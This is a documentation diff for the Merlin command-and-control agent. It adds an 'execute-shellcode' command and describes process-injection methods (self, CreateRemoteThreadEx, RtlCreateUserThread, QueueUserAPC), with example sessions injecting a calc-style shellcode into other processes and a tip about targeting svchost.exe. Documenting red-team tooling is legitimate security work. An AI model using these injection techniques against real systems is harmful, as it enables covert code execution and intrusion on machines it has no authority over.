@@ -24,8 +24,9 @@ Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» help
 
 Available commands:
 * [cmd](#cmd)
-* [back]()
-* [download]()
+* [back](#back)
+* [download](#download)
+* [execute-shellcode](#execute-shellcode)
 * [info](#info)
 * [kill](#kill)
 * [main](#main)
@@ -79,6 +80,79 @@ Example:
 ```
 Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» back
 Merlin»
+```
+
+## execute-shellcode
+The `execute-shellcode` command is used to have the Agent execute the provided shellcode. This command became available in version `0.6.4` and is only supported for Windows agents.
+
+The `execute-shellcode` command takes the shellcode you want to execute at the last argument. Shellcode can be provided using an absolute filepath or by pasting it directly into the terminal in one of the following formats:
+  * Hex (i.e. `5051525356`)
+  * `0x50, 0x51, 0x52, 0x53, 0x56` with or without spaces and commas
+  * `\x50\x51\x52\x53\x56`
+  * Base64 encoded version of the above formats
+  * A file containing any of the above formats or just a raw byte file
+
+**WARNING** Shellcode injection and execution could cause a process to crash so choose wisely
+
+**NOTE** If Cobalt Strike's Beacon is injected using one of these methods, exiting the Beacon will cause the process to die too.
+
+The agent can execute shellcode using one of the following methods:
+  * self
+  * remote
+  * RtlCreateUserThread
+  * UserAPC
+
+### self
+The `self` method allocates space within the Merlin Agent process and executes the shellcode. 
+
+Syntax is `execute-shellcode self <SHELLCODE>`
+
+Example:
+```
+Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» execute-shellcode self 505152535657556A605A6863616C6354594883EC2865488B32488B7618488B761048AD488B30488B7E3003573C8B5C17288B741F204801FE8B541F240FB72C178D5202AD813C0757696E4575EF8B741F1C4801FE8B34AE4801F799FFD74883C4305D5F5E5B5A5958C3
+[-]Created job joQNJONrEK for agent c1090dbc-f2f7-4d90-a241-86e0c0217786
+Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» [+]Results for job joQNJONrEK
+[+]Shellcode executed successfully
+```
+
+### remote
+The `remote` method creates a thread in another process using the [CreateRemoteThreadEx](https://docs.microsoft.com/en-us/windows/desktop/api/processthreadsapi/nf-processthreadsapi-createremotethreadex) Windows API call.
+
+Syntax is `execute-shellcode remote <PID> <SHELLCODE>` where PID is the Process ID you want to execute the shellcode under.
+
+Example:
+```
+Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» execute-shellcode remote 6560 0x50, 0x51, 0x52, 0x53, 0x56, 0x57, 0x55, 0x6A, 0x60, 0x5A, 0x68, 0x63, 0x61, 0x6C, 0x63, 0x54, 0x59, 0x48, 0x83, 0xEC, 0x28, 0x65, 0x48, 0x8B, 0x32, 0x48, 0x8B, 0x76, 0x18, 0x48, 0x8B, 0x76, 0x10, 0x48, 0xAD, 0x48, 0x8B, 0x30, 0x48, 0x8B, 0x7E, 0x30, 0x03, 0x57, 0x3C, 0x8B, 0x5C, 0x17, 0x28, 0x8B, 0x74, 0x1F, 0x20, 0x48, 0x01, 0xFE, 0x8B, 0x54, 0x1F, 0x24, 0x0F, 0xB7, 0x2C, 0x17, 0x8D, 0x52, 0x02, 0xAD, 0x81, 0x3C, 0x07, 0x57, 0x69, 0x6E, 0x45, 0x75, 0xEF, 0x8B, 0x74, 0x1F, 0x1C, 0x48, 0x01, 0xFE, 0x8B, 0x34, 0xAE, 0x48, 0x01, 0xF7, 0x99, 0xFF, 0xD7, 0x48, 0x83, 0xC4, 0x30, 0x5D, 0x5F, 0x5E, 0x5B, 0x5A, 0x59, 0x58, 0xC3
+[-]Created job PRumZQYBFR for agent c1090dbc-f2f7-4d90-a241-86e0c0217786
+Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» [+]Results for job PRumZQYBFR
+[+]Shellcode executed successfully
+```
+
+### RtlCreateUserThread
+The `rtlcreateuserthread` method creates a thread in another process using the undocumented RtlCreateUserThread Windows API call.
+
+Syntax is `execute-shellcode rtlcreateuserthread <PID> <SHELLCODE>` where PID is the Process ID you want to execute the shellcode under.
+
+Example:
+```
+Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» execute-shellcode rtlcreateuserthread 6560 \x50\x51\x52\x53\x56\x57\x55\x6A\x60\x5A\x68\x63\x61\x6C\x63\x54\x59\x48\x83\xEC\x28\x65\x48\x8B\x32\x48\x8B\x76\x18\x48\x8B\x76\x10\x48\xAD\x48\x8B\x30\x48\x8B\x7E\x30\x03\x57\x3C\x8B\x5C\x17\x28\x8B\x74\x1F\x20\x48\x01\xFE\x8B\x54\x1F\x24\x0F\xB7\x2C\x17\x8D\x52\x02\xAD\x81\x3C\x07\x57\x69\x6E\x45\x75\xEF\x8B\x74\x1F\x1C\x48\x01\xFE\x8B\x34\xAE\x48\x01\xF7\x99\xFF\xD7\x48\x83\xC4\x30\x5D\x5F\x5E\x5B\x5A\x59\x58\xC3
+[-]Created job CCWrmdLIFQ for agent c1090dbc-f2f7-4d90-a241-86e0c0217786
+Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» [+]Results for job CCWrmdLIFQ
+[+]Shellcode executed successfully
+```
+### UserAPC
+The `userapc` method creates a thread in another process using the [QueueUserAPC](https://docs.microsoft.com/en-us/windows/desktop/api/processthreadsapi/nf-processthreadsapi-queueuserapc) Windows API call.
+
+Syntax is `execute-shellcode userapc <PID> <SHELLCODE>` where PID is the Process ID you want to execute the shellcode under.
+
+**NOTE:** This method is highly unstable and therefore was intentionally not added to the tab completion list of available methods. The current implementation requires the process to have more than 1 thread. All remaining threads will have a user-mode APC queued to execute the shellcode and could result in multiple instance of execution. This method frequently causes processes to crash. Additionally, the shellcode might not execute at all if none of the threads were in an alertable state. The `svchost.exe` process usually provides a little better choice, but still not guaranteed. 
+
+Example:
+```
+Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» execute-shellcode userapc 4824 /home/rickastley/calc.bin
+[-]Created job NPQGRntaQX for agent c1090dbc-f2f7-4d90-a241-86e0c0217786
+Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» [+]Results for job NPQGRntaQX
+[+]Shellcode executed successfully
 ```
 
 ## download
